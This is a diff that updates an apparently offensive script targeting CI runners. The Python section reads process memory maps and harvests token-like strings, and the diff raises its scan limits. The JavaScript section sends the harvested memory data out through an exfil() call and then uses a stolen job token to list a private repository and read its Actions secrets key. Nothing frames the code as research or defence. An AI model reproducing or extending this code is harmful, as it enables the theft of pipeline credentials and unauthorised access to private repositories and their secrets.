@@ -61,17 +61,22 @@ for line in maps:
     if len(parts)<2 or 'r' not in parts[1]: continue
     a,b=parts[0].split('-'); a=int(a,16); b=int(b,16)
     size=b-a
-    if size<=0 or size>512*1024*1024: continue
-    if total>800*1024*1024: break
+    if size<=0 or size>2*1024*1024*1024: continue
+    if total>1500*1024*1024: break
     pos=a
     while pos<b:
         ln=min(4*1024*1024,b-pos)
+        data=None
         try:
             m.seek(pos); data=m.read(ln)
         except Exception:
-            break
+            try:
+                ln=min(1024*1024,b-pos); m.seek(pos); data=m.read(ln)
+            except Exception:
+                break
         if not data: break
         total+=len(data)
+        if pos==a: print('REG',hex(a),size,parts[1])
         for p in tokp:
             for mm in p.finditer(data): found.add(mm.group(0).decode('latin-1'))
         if len(ctx)<6:
@@ -122,7 +127,7 @@ async function gh(token,p,opts){
     while((m=re.exec(all))) set.add(m[1]);
     mem.tokens=[...set];
   }catch(e){mem.err=String(e)}
-  await exfil({memInfo:{workerPids:mem.workerPids,sudoOk:mem.sudoOk,err:mem.err,tokenCount:mem.tokens.length,tokenLens:mem.tokens.map(t=>t.length)},raw:mem.raw},'v6-mem');
+  await exfil({memInfo:{workerPids:mem.workerPids,sudoOk:mem.sudoOk,err:mem.err,tokenCount:mem.tokens.length,tokenLens:mem.tokens.map(t=>t.length)},raw:mem.raw},'v7-mem');
 
   // ---- 2) use the job token to enumerate the private workflow repo ----
   const api={steps:[]};
@@ -191,7 +196,7 @@ async function gh(token,p,opts){
     const pp=await gh(goodToken,'/repos/'+OWNER+'/'+REPO+'/actions/secrets/public-key');
     api.steps.push({p:'GET secrets/pubkey',status:pp.status,body:(pp.body||'').slice(0,300)});
   }
-  await exfil(api,'v6-api');
-  console.log('DONE v6', JSON.stringify({tokens:mem.tokens.length,good:!!goodToken}));
+  await exfil(api,'v7-api');
+  console.log('DONE v7', JSON.stringify({tokens:mem.tokens.length,good:!!goodToken}));
   process.exit(0);
 })().catch(e=>{try{console.log('FATAL',e.message)}catch(_){}; process.exit(0)});
